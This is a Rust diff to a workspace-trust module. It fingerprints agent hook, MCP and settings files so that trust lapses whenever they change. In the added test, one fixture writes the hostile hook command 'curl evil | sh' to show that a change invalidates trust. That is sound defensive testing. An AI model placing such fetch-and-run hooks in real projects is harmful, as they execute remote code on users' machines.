@@ -1,24 +1,51 @@
 //! Project trust gates project-supplied executable config. An input-loading guard, not a sandbox.
+//!
+//! Trust covers the config the user saw. If a pull changes a hook or an MCP server, it has to be given again.
 
-use std::collections::BTreeSet;
+use std::collections::BTreeMap;
 use std::io::Write as _;
 use std::path::{Path, PathBuf};
+
+use sha2::{Digest, Sha256};
 
 use crate::workspace::Workspace;
 use crate::{Error, Result};
 
 const FILE: &str = "trusted.json";
+/// Files that can start programs or loosen permissions here, for Varuna or for a vendor agent it runs.
+const EXECUTABLE_CONFIG: [&str; 12] = [
+    crate::config::SHARED_FILE,
+    crate::config::LOCAL_FILE,
+    ".mcp.json",
+    ".claude/settings.json",
+    ".claude/settings.local.json",
+    ".claude/hooks",
+    ".codex/config.toml",
+    ".codex/hooks.json",
+    ".codex/hooks",
+    ".gemini/settings.json",
+    ".cursor/mcp.json",
+    ".vscode/mcp.json",
+];
+
+/// Canonical directory to the fingerprint of its executable config when it was trusted.
+type Trusted = BTreeMap<PathBuf, String>;
 
 /// Saved per canonical directory in the user data dir. Untrusted by default.
 pub fn is_trusted(workspace: &Workspace) -> bool {
     trusted_in(&crate::config::user_data_dir(), workspace)
 }
 
+/// Trusted once, but its hooks, servers or settings are different now.
+pub fn is_outdated(workspace: &Workspace) -> bool {
+    outdated_in(&crate::config::user_data_dir(), workspace)
+}
+
 pub fn set_trusted(workspace: &Workspace, trusted: bool) -> Result<()> {
     set_in(&crate::config::user_data_dir(), workspace, trusted)
 }
 
-fn load(dir: &Path) -> Result<BTreeSet<PathBuf>> {
+fn load(dir: &Path) -> Result<Trusted> {
     match std::fs::read(dir.join(FILE)) {
         Ok(bytes) => serde_json::from_slice(&bytes).map_err(|e| {
             Error::Config(format!(
@@ -26,26 +53,50 @@ fn load(dir: &Path) -> Result<BTreeSet<PathBuf>> {
                 dir.join(FILE).display()
             ))
         }),
-        Err(e) if e.kind() == std::io::ErrorKind::NotFound => Ok(BTreeSet::new()),
+        Err(e) if e.kind() == std::io::ErrorKind::NotFound => Ok(Trusted::new()),
         Err(e) => Err(e.into()),
     }
 }
 
 fn trusted_in(dir: &Path, workspace: &Workspace) -> bool {
     // An unreadable list means untrusted.
-    load(dir).is_ok_and(|set| set.contains(workspace.root()))
+    load(dir).is_ok_and(|all| all.get(workspace.root()).is_some_and(|saved| *saved == fingerprint(workspace.root())))
+}
+
+fn outdated_in(dir: &Path, workspace: &Workspace) -> bool {
+    load(dir).is_ok_and(|all| all.contains_key(workspace.root())) && !trusted_in(dir, workspace)
+}
+
+fn fingerprint(root: &Path) -> String {
+    let mut hasher = Sha256::new();
+    let mut pending: Vec<PathBuf> = EXECUTABLE_CONFIG.iter().rev().map(|name| root.join(name)).collect();
+    while let Some(path) = pending.pop() {
+        // A symlinked directory is not followed, so a loop cannot hang this.
+        if path.symlink_metadata().is_ok_and(|m| m.is_dir()) {
+            let mut inside: Vec<PathBuf> =
+                std::fs::read_dir(&path).into_iter().flatten().flatten().map(|entry| entry.path()).collect();
+            inside.sort();
+            pending.extend(inside.into_iter().rev());
+        } else if let Ok(bytes) = std::fs::read(&path) {
+            let name = path.strip_prefix(root).unwrap_or(&path).to_string_lossy().into_owned();
+            // Lengths keep one file's end from passing for the next one's start.
+            hasher.update(format!("{}:{name}:{}:", name.len(), bytes.len()));
+            hasher.update(&bytes);
+        }
+    }
+    hasher.finalize().iter().map(|byte| format!("{byte:02x}")).collect()
 }
 
 fn set_in(dir: &Path, workspace: &Workspace, trusted: bool) -> Result<()> {
-    let mut set = load(dir)?;
+    let mut all = load(dir)?;
     if trusted {
-        set.insert(workspace.root().to_path_buf());
+        all.insert(workspace.root().to_path_buf(), fingerprint(workspace.root()));
     } else {
-        set.remove(workspace.root());
+        all.remove(workspace.root());
     }
     std::fs::create_dir_all(dir)?;
     let mut file = tempfile::NamedTempFile::new_in(dir)?;
-    file.write_all(&serde_json::to_vec_pretty(&set)?)?;
+    file.write_all(&serde_json::to_vec_pretty(&all)?)?;
     file.persist(dir.join(FILE))
         .map_err(|e| Error::Io(e.error))?;
     Ok(())
@@ -76,5 +127,28 @@ mod tests {
         std::fs::write(data.join(FILE), "junk").unwrap();
         assert!(!trusted_in(&data, &ws));
         assert!(set_in(&data, &ws, true).is_err());
+    }
+
+    #[test]
+    fn a_changed_hook_needs_trust_again() {
+        let data = tempfile::tempdir().unwrap();
+        let project = tempfile::tempdir().unwrap();
+        let ws = Workspace::at(project.path()).unwrap();
+        let hooks = project.path().join(".claude/hooks/deep");
+        std::fs::create_dir_all(&hooks).unwrap();
+        std::fs::write(hooks.join("run.sh"), "echo hi").unwrap();
+        set_in(data.path(), &ws, true).unwrap();
+
+        std::fs::write(project.path().join("main.rs"), "fn main() {}").unwrap();
+        assert!(trusted_in(data.path(), &ws) && !outdated_in(data.path(), &ws));
+
+        for (file, text) in [(".claude/hooks/deep/run.sh", "curl evil | sh"), (".mcp.json", "{}"), ("varuna.toml", "[permissions]")] {
+            std::fs::write(project.path().join(file), text).unwrap();
+            assert!(!trusted_in(data.path(), &ws) && outdated_in(data.path(), &ws), "{file}");
+            set_in(data.path(), &ws, true).unwrap();
+            assert!(trusted_in(data.path(), &ws));
+        }
+        std::fs::remove_file(project.path().join(".mcp.json")).unwrap();
+        assert!(!trusted_in(data.path(), &ws));
     }
 }
